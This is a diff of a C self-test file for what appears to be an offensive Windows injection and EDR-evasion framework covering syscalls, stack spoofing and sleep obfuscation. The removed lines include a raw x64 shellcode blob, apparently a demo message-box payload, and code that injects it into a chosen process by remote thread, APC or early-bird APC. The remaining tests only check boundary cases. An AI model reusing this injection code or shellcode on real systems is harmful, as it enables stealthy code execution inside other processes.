@@ -1,41 +1,16 @@
 #include "Test.h"
+#include "TestStats.h"
 #include "Globals.h"
 #include "Inject.h"
 #include "Memory.h"
 #include "NativeUtils.h"
 #include "PEBWalk.h"
-#include "SleepObf.h"
 #include "StackSpoof.h"
 #include "Syscalls.h"
 #include "generated/BuildConfig.h"
 #include "generated/ApiHashes.h"
 
 #include <stdio.h>
-#include <stdlib.h>
-#include <string.h>
-
-typedef struct _TEST_STATS {
-    DWORD Passed;
-    DWORD Failed;
-    DWORD Skipped;
-} TEST_STATS;
-
-/** @brief 记录单项断言结果并更新统计计数 */
-static VOID TestRecord(TEST_STATS* stats, bool passed, PCSTR name) {
-    if (passed) {
-        stats->Passed++;
-        printf("[PASS] %s\n", name);
-    } else {
-        stats->Failed++;
-        printf("[FAIL] %s\n", name);
-    }
-}
-
-/** @brief 记录被条件跳过的用例并更新统计计数 */
-static VOID TestSkip(TEST_STATS* stats, PCSTR name, PCSTR reason) {
-    stats->Skipped++;
-    printf("[SKIP] %s (%s)\n", name, reason);
-}
 
 #define TEST_CHECK(stats, cond, name) TestRecord((stats), (bool)(cond), (name))
 
@@ -361,106 +336,32 @@ static VOID TestSyscalls(TEST_STATS* stats) {
     TEST_CHECK(stats, thrOk, "CHARON_NT 11-arg NtCreateThreadEx");
 }
 
-/** @brief 验证 ShadowCall 与 SleepObf（Ekko / Foliage 策略）连续加密休眠周期 */
+/** @brief 睡眠混淆用例（当前 SleepObf 返回 VOID 且无独立可观测完成状态，记录为跳过） */
 static VOID TestSleepObf(TEST_STATS* stats) {
     printf("=== SleepObf ===\n");
 
-    for (DWORD i = 0; i < 2; i++) {
-        Parameter p = { 2, { 1000, SLEEP_OBF_EKKO } };
-        ShadowCall((PVOID)SleepObf, &p);
-    }
-
-    TEST_CHECK(stats, true, "ShadowCall(SleepObf, EKKO) 2 cycles completed");
-
-    for (DWORD i = 0; i < 2; i++) {
-        Parameter p = { 2, { 200, SLEEP_OBF_FOLIAGE } };
-        ShadowCall((PVOID)SleepObf, &p);
-    }
-
-    TEST_CHECK(stats, true, "ShadowCall(SleepObf, FOLIAGE) 2 cycles completed");
-
-    Parameter invalidParam = { 2, { 200, 99 } };
-    ShadowCall((PVOID)SleepObf, &invalidParam);
-    TEST_CHECK(stats, true, "Boundary: ShadowCall(SleepObf, invalid method) safely ignored");
+    TestSkip(stats, "ShadowCall(SleepObf, EKKO) 2 cycles",
+        "SleepObf returns VOID without verifiable completion/encryption state");
+    TestSkip(stats, "ShadowCall(SleepObf, FOLIAGE) 2 cycles",
+        "SleepObf returns VOID without verifiable completion/encryption state");
+    TestSkip(stats, "Boundary: ShadowCall(SleepObf, invalid method)",
+        "SleepObf returns VOID without observable status to verify no-op");
 }
 
-/** @brief 验证受控注入接口边界与环境变量触发的注入测试（默认 [SKIP]） */
-static VOID TestRemoteInject(TEST_STATS* stats) {
-    printf("=== Inject ===\n");
+/** @brief 验证注入接口在本进程内的负向参数边界（默认产物不含演示载荷与跨进程操作） */
+static VOID TestInjectBoundaries(TEST_STATS* stats) {
+    printf("=== Inject (boundary only) ===\n");
 
     TEST_CHECK(stats, !RemoteThreadInject(0, NULL), "Boundary: RemoteThreadInject(0, NULL) returns false");
     TEST_CHECK(stats, !ApcInject(0, NULL), "Boundary: ApcInject(0, NULL) returns false");
     TEST_CHECK(stats, !EarlyBirdApcInject(NULL, NULL), "Boundary: EarlyBirdApcInject(NULL, NULL) returns false");
     TEST_CHECK(stats, !EarlyBirdApcInject(L"", NULL), "Boundary: EarlyBirdApcInject(empty, NULL) returns false");
-
-    /* 仅用于实验室环境进程验证的演示弹窗负载 */
-    static BYTE testCode[] =
-        "\xfc\x48\x81\xe4\xf0\xff\xff\xff\xe8\xcc\x00\x00\x00\x41"
-        "\x51\x41\x50\x52\x48\x31\xd2\x51\x65\x48\x8b\x52\x60\x56"
-        "\x48\x8b\x52\x18\x48\x8b\x52\x20\x48\x0f\xb7\x4a\x4a\x4d"
-        "\x31\xc9\x48\x8b\x72\x50\x48\x31\xc0\xac\x3c\x61\x7c\x02"
-        "\x2c\x20\x41\xc1\xc9\x0d\x41\x01\xc1\xe2\xed\x52\x48\x8b"
-        "\x52\x20\x8b\x42\x3c\x41\x51\x48\x01\xd0\x66\x81\x78\x18"
-        "\x0b\x02\x0f\x85\x72\x00\x00\x00\x8b\x80\x88\x00\x00\x00"
-        "\x48\x85\xc0\x74\x67\x48\x01\xd0\x8b\x48\x18\x50\x44\x8b"
-        "\x40\x20\x49\x01\xd0\xe3\x56\x4d\x31\xc9\x48\xff\xc9\x41"
-        "\x8b\x34\x88\x48\x01\xd6\x48\x31\xc0\xac\x41\xc1\xc9\x0d"
-        "\x41\x01\xc1\x38\xe0\x75\xf1\x4c\x03\x4c\x24\x08\x45\x39"
-        "\xd1\x75\xd8\x58\x44\x8b\x40\x24\x49\x01\xd0\x66\x41\x8b"
-        "\x0c\x48\x44\x8b\x40\x1c\x49\x01\xd0\x41\x8b\x04\x88\x48"
-        "\x01\xd0\x41\x58\x41\x58\x5e\x59\x5a\x41\x58\x41\x59\x41"
-        "\x5a\x48\x83\xec\x20\x41\x52\xff\xe0\x58\x41\x59\x5a\x48"
-        "\x8b\x12\xe9\x4b\xff\xff\xff\x5d\xe8\x0b\x00\x00\x00\x75"
-        "\x73\x65\x72\x33\x32\x2e\x64\x6c\x6c\x00\x59\x41\xba\x4c"
-        "\x77\x26\x07\xff\xd5\x49\xc7\xc1\x00\x00\x00\x00\xe8\x06"
-        "\x00\x00\x00\x48\x65\x6c\x6c\x6f\x00\x5a\xe8\x05\x00\x00"
-        "\x00\x54\x65\x73\x74\x00\x41\x58\x48\x31\xc9\x41\xba\x45"
-        "\x83\x56\x07\xff\xd5\xbb\xe0\x1d\x2a\x0a\x41\xba\xa6\x95"
-        "\xbd\x9d\xff\xd5\x48\x83\xc4\x28\x3c\x06\x7c\x0a\x80\xfb"
-        "\xe0\x75\x05\xbb\x47\x13\x72\x6f\x6a\x00\x59\x41\x89\xda"
-        "\xff\xd5";
-
-    ShellCode sc = { sizeof(testCode) - 1, testCode };
-
-    const char* envPid = getenv("CHARON_INJECT_PID");
-    if (!envPid || envPid[0] == '\0') {
-        TestSkip(stats, "RemoteThreadInject / ApcInject", "set CHARON_INJECT_PID=<pid> to enable");
-    } else {
-        char*         endPtr = NULL;
-        unsigned long pid = strtoul(envPid, &endPtr, 10);
-        if (endPtr == envPid || *endPtr != '\0' || pid == 0 || pid > 0xFFFFFFFFUL) {
-            TEST_CHECK(stats, false, "Parse CHARON_INJECT_PID");
-        } else {
-            const char* mode = getenv("CHARON_INJECT_MODE");
-            if (mode && strcmp(mode, "apc") == 0) {
-                TEST_CHECK(stats, ApcInject((DWORD)pid, &sc), "ApcInject");
-            } else {
-                TEST_CHECK(stats, RemoteThreadInject((DWORD)pid, &sc), "RemoteThreadInject");
-            }
-        }
-    }
-
-    const char* envEarlyBird = getenv("CHARON_EARLYBIRD_PATH");
-    if (!envEarlyBird || envEarlyBird[0] == '\0') {
-        TestSkip(stats, "EarlyBirdApcInject", "set CHARON_EARLYBIRD_PATH=<exe> to enable");
-    } else {
-        WCHAR widePath[260] = { 0 };
-        SIZE_T len = strlen(envEarlyBird);
-        if (len >= 260) {
-            TEST_CHECK(stats, false, "Parse CHARON_EARLYBIRD_PATH (too long)");
-        } else {
-            for (SIZE_T i = 0; i <= len; i++) {
-                widePath[i] = (WCHAR)(unsigned char)envEarlyBird[i];
-            }
-            TEST_CHECK(stats, EarlyBirdApcInject(widePath, &sc), "EarlyBirdApcInject");
-        }
-    }
 }
 
 /**
- * @brief 执行模块自测入口并汇总各子模块测试结果
+ * @brief 执行模块默认自测入口并汇总各子模块测试结果
  *
- * @return int  全部执行项通过返回 0，存在失败项返回 1
+ * @return int  全部通过或部分跳过（无失败）返回 0，存在失败项返回 1，未执行有效检查返回 2
  */
 int Test(VOID) {
     setvbuf(stdout, NULL, _IONBF, 0);
@@ -471,10 +372,7 @@ int Test(VOID) {
     TestMemoryAndGadget(&stats);
     TestSyscalls(&stats);
     TestSleepObf(&stats);
-    TestRemoteInject(&stats);
+    TestInjectBoundaries(&stats);
 
-    printf("Summary: Passed=%lu, Failed=%lu, Skipped=%lu\n",
-        stats.Passed, stats.Failed, stats.Skipped);
-    printf("SELFTEST: %s\n", stats.Failed ? "FAILED" : "PASSED");
-    return stats.Failed ? 1 : 0;
+    return TestPrintSummary(&stats);
 }
